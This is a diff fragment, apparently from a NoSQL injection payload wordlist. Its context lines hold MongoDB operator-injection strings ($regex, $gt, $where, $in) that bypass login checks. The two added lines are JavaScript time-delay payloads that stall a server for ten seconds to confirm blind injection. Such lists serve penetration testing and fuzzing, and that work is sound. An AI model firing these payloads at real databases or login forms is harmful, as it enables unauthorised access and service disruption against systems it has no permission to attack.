@@ -18,3 +18,5 @@ JSON:{"username":{"$regex":"^a"},"password":{"$gt":""}}
 JSON:{"$where":"function(){return true}"}
 JSON:{"user":{"$in":["admin","root"]},"pass":{"$exists":true}}
 db.users.find({})
+;var date = new Date(); do{curDate = new Date();}while(curDate-date<10000)
+0;var date=new Date(); do{curDate = new Date();}while(curDate-date<10000)
